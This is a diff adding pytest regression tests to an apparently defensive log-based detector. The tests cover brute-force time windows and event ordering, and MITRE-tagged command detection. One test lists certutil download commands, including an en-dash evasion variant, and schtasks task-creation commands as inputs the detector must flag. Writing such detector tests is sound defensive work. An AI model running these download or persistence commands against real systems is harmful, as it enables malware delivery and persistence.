@@ -173,3 +173,52 @@ def test_dump_file_not_reported_as_domain():
 def test_api_exception_warns_once(capsys):
     summarise([finding()], FakeClient(boom=True))
     assert capsys.readouterr().err.count("warning") == 1
+
+
+# ---- time-window / ordering / evasion regressions -------------------------
+def auth(event, ts, ip="1.2.3.4", host="S"):
+    return {"ts": ts, "host": host, "event": event, "src_ip": ip}
+
+
+def test_brute_force_requires_time_window():
+    # 5 failures spread over 5 days must NOT fire.
+    slow = [auth("login_failed", f"2026-01-0{d}T09:00:00Z") for d in range(1, 6)]
+    assert detect(slow) == []
+    # 5 failures inside 4 minutes must fire.
+    fast = [auth("login_failed", f"2026-01-01T09:0{m}:00Z") for m in range(5)]
+    assert [f.technique for f in detect(fast)] == ["T1110"]
+
+
+def test_brute_force_uses_ts_not_file_order():
+    # Success is listed LAST in the file but happened BEFORE the failures -> no escalation.
+    evs = [auth("login_failed", f"2026-01-01T09:0{m}:00Z") for m in range(1, 6)]
+    evs.append(auth("login_success", "2026-01-01T08:00:00Z"))
+    assert detect(evs)[0].severity == "medium"
+    # Success listed FIRST in the file but happened after the burst -> escalates.
+    evs = [auth("login_success", "2026-01-01T09:07:00Z")] + \
+          [auth("login_failed", f"2026-01-01T09:0{m}:00Z") for m in range(1, 6)]
+    assert detect(evs)[0].severity == "high"
+
+
+def test_brute_force_success_long_after_burst_does_not_escalate():
+    evs = [auth("login_failed", f"2026-01-01T09:0{m}:00Z") for m in range(5)]
+    evs.append(auth("login_success", "2026-01-02T09:00:00Z"))
+    assert detect(evs)[0].severity == "medium"
+
+
+def test_certutil_and_schtasks_flag_variants_fire():
+    cases = [
+        ("certutil -urlcache -f http://a/b c", "T1105"),
+        ("certutil /urlcache /f http://a/b c", "T1105"),
+        ("CERTUTIL.EXE \u2013urlcache -split -f http://a/b c", "T1105"),
+        ("certutil -verifyctl -f -split http://a/b", "T1105"),
+        ("schtasks /create /tn x /tr y", "T1053.005"),
+        ("schtasks -create -tn x -tr y", "T1053.005"),
+        ("SCHTASKS.EXE /Create /tn x /tr y", "T1053.005"),
+    ]
+    for cmd, tech in cases:
+        assert [f.technique for f in detect([ev(cmd)])] == [tech], cmd
+
+
+def test_certutil_schtasks_benign_do_not_fire():
+    assert detect([ev("certutil -hashfile a.bin sha256"), ev("schtasks /query /fo list")]) == []
